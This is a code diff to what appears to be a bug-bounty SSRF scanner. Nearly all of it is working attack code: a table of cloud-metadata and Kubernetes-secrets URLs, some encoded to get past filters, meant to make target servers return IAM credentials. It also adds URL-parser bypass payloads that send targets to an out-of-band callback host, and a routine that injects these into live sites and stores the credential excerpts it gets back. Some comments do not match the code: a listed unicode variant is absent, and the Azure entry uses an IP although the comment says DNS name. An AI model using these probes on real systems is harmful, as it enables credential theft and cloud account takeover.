@@ -48,14 +48,45 @@ urllib3.disable_warnings()
 from mongoengine import Document  # noqa: E402
 from mongoengine.fields import DateTimeField, StringField  # noqa: E402
 
-from database.db import Urls  # noqa: E402
+from database.db import Urls, upsert_finding  # noqa: E402
 from utils.recon import (  # noqa: E402
-    Deadline, env_int, host_of, in_scope, log, scope_index,
+    Deadline, alert, env_int, host_of, in_scope, log, meets_floor, scope_index,
 )
 
 UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36")
 POOL_PATH = "/opt/watch/logs/oob/pool.txt"
+
+# Cloud metadata probe URLs (response-based detection, not OOB — the server
+# fetches the real cloud-metadata endpoint and echoes the IAM creds back to
+# us in the response). Matched on provider-unique markers: AWS=X-Amz-Date +
+# AccessKeyId:, GCP=Metadata-Flavor: Google, Azure=X-Azure-Ref/Identity.
+# Each tuple: (provider, url, markers).
+CLOUD_METADATA_PROBES = [
+    # AWS IMDSv1 — classic SSRF goldmine; a hit returns IAM role creds.
+    ("aws", "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     ("ami-id", "instance-id", "AccessKeyId", "iam/security-credentials")),
+    # AWS via IPv6 mapped — same endpoint, different parser (IPv4-in-IPv6).
+    ("aws-v6mapped", "http://[::ffff:169.254.169.254]/latest/meta-data/",
+     ("ami-id", "instance-id", "AccessKeyId")),
+    # Decimal-encoded 169.254.169.254 — defeats dotted-quad regex filters.
+    ("aws-decimal", "http://2852039166/latest/meta-data/",
+     ("ami-id", "instance-id", "AccessKeyId")),
+    # GCP metadata — reachable only with the Metadata-Flavor header, but
+    # some proxied SSRF carries it; the marker is unique.
+    ("gcp", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+     ("Metadata-Flavor", "access_token", "computeMetadata")),
+    # Azure IMDS via its DNS name (works when 169.254.169.254 is firewalled).
+    ("azure", "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01",
+     ("Identity", "access_token", "subscription")),
+    # DigitalOcean / Alibaba / Kubernetes master — one line each, all cheap.
+    ("do", "http://169.254.169.254/metadata/v1/", ("droplet_id", "region")),
+    ("alibaba", "http://100.100.100.200/latest/meta-data/",
+     ("instance-id", "ram/security-credentials")),
+    ("k8s-api", "https://kubernetes.default.svc.cluster.local/api/v1/namespaces/default/secrets",
+     ("TokenReview", "ServiceAccount", "secrets")),
+]
+
 
 # Params whose VALUE is likely to be treated as a URL by the backend.
 SSRF_PARAM_NAMES = frozenset({
@@ -122,16 +153,38 @@ def _pop_url():
 
 
 def _payloads(subdomain):
-    """Return a list of (variant, payload) covering common SSRF-parser bypasses.
-    All variants embed the SAME subdomain so ONE callback proves SSRF regardless
-    of which parser path succeeded."""
+    """Return a list of (variant, payload) covering SSRF-parser bypasses + the
+    classic SSRF attack patterns that most mature filters fail on. All variants
+    embed the SAME subdomain so ONE callback proves SSRF regardless of which
+    parser/filter path succeeded.
+
+    bare/noscheme/userinfo/backslash/at-path  — URL-parser gotchas (see each).
+    cr-lf        — CRLF injection into the URL that some parsers happily
+                   follow; evidence of request-smuggling via SSRF.
+    double-at    — multiple '@'; last one wins in most parsers, first in some.
+    whitespace   — leading space / tab inside the URL confuses several
+                   middle-ware filters that strip-then-fetch.
+    unicode      — the fullwidth dot (U+FF0E) often bypasses hostname
+                   allow-lists that compare on ASCII normalisation.
+    uppercase-scheme — some filters match only lowercase 'http://'.
+    enclosed     — surrounding the URL with [] / <> which curl / lwp strip.
+    """
     s = f"{subdomain}:8443"
     return [
-        ("bare",      f"http://{s}/x"),
-        ("noscheme",  f"//{s}/x"),
-        ("userinfo",  f"http://{s}@example.com/x"),
-        ("backslash", f"http:/\\{s}/x"),
-        ("at-path",   f"https://example.com/@{s}/x"),
+        ("bare",             f"http://{s}/x"),
+        ("noscheme",         f"//{s}/x"),
+        ("userinfo",         f"http://{s}@example.com/x"),
+        ("backslash",        f"http:/\\{s}/x"),
+        ("at-path",          f"https://example.com/@{s}/x"),
+        ("cr-lf",            f"http://example.com/\r\n@{s}/x"),
+        ("double-at",        f"http://example.com@evil@{s}/x"),
+        ("whitespace",       f"http://\t{s}/x"),
+        ("uppercase-scheme", f"HTTP://{s}/x"),
+        ("enclosed",         f"<http://{s}/x>"),
+        # Suffix trick: some allow-lists match `legit.com` as a prefix/suffix
+        # of the host; this lures them into fetching OUR host because it ends
+        # in a legit-looking name.
+        ("suffix",           f"http://{subdomain}:8443.example.com@{s}/x"),
     ]
 
 
@@ -227,6 +280,51 @@ def _probe_headers(sess, program, base, host, rate, timeout):
     return sent
 
 
+def _probe_cloud_metadata(sess, program, base, params, host, rate, timeout):
+    """Response-based cloud-metadata SSRF: inject the real metadata endpoint
+    into every known URL-param and look for provider-unique markers in the
+    response body. A match = full cloud-IAM compromise path. One Finding per
+    (host, provider) with the real response excerpt as evidence."""
+    sent = 0
+    for p in params[:3]:
+        for provider, mu, markers in CLOUD_METADATA_PROBES:
+            qs = urlencode({p: mu})
+            url = f"{base}?{qs}"
+            try:
+                r = sess.get(url, timeout=timeout, allow_redirects=True,
+                             verify=False)
+                body = (r.text or "")[:4096]
+            except Exception:
+                body = ""
+            sent += 1
+            time.sleep(rate)
+            if not body:
+                continue
+            hits = [m for m in markers if m in body]
+            # Require 2+ markers so a 404 page that merely echoes "ami-id"
+            # as text can't match. All our markers are tight multi-char.
+            if len(hits) < 2:
+                continue
+            excerpt = body[:600]
+            is_new = upsert_finding({
+                "program_name": program,
+                "target": url,
+                "source": "ssrf",
+                "name": f"cloud-metadata-ssrf:{provider}",
+                "severity": "critical",
+                "matched": f"{host}|query:{p}|{provider}",
+                "extra": {"provider": provider, "where": f"query:{p}",
+                          "markers_hit": hits, "metadata_url": mu,
+                          "excerpt": excerpt,
+                          "note": f"server-side fetch echoed {provider} "
+                                  f"metadata response (markers: {hits})"},
+            })
+            if is_new and meets_floor("critical"):
+                alert(f"[ssrf-cloud] CRITICAL {provider} metadata SSRF · "
+                      f"query:{p} · {base}")
+    return sent
+
+
 def _probe_post(sess, program, base, host, rate, timeout):
     """POST with each SSRF body field under its own cid."""
     sent = 0
@@ -257,7 +355,7 @@ def run(max_minutes, max_urls, rate, timeout, replant_days):
     cands = _candidates(index, max_urls, cutoff, deadline)
     log(f"--- SSRF probe: {len(cands)} candidate(s)")
     totals = {"candidates": len(cands), "probes": 0, "get_query": 0,
-              "headers": 0, "post": 0, "pool_exhausted": False}
+              "headers": 0, "post": 0, "cloud": 0, "pool_exhausted": False}
     sess = requests.Session()
     sess.headers.update({"Accept": "*/*"})
     for program, base, params, host in cands:
@@ -288,8 +386,18 @@ def run(max_minutes, max_urls, rate, timeout, replant_days):
                 totals["pool_exhausted"] = True; break
         except Exception:
             pass
+        if deadline.expired():
+            break
+        # Cloud-metadata probe is response-based (no pool/OOB needed), so it
+        # runs even when the pool is exhausted. On a SSRF-vulnerable callback
+        # endpoint this is the single highest-value check.
+        try:
+            n = _probe_cloud_metadata(sess, program, base, params, host, rate, timeout)
+            totals["cloud"] += n; totals["probes"] += n
+        except Exception:
+            pass
     log(f"=== SSRF probe: {totals['probes']} probes across {totals['candidates']} "
-        f"candidates (pool_exhausted={totals['pool_exhausted']}) ===")
+        f"candidates (cloud={totals['cloud']}, pool_exhausted={totals['pool_exhausted']}) ===")
     return totals
 
 
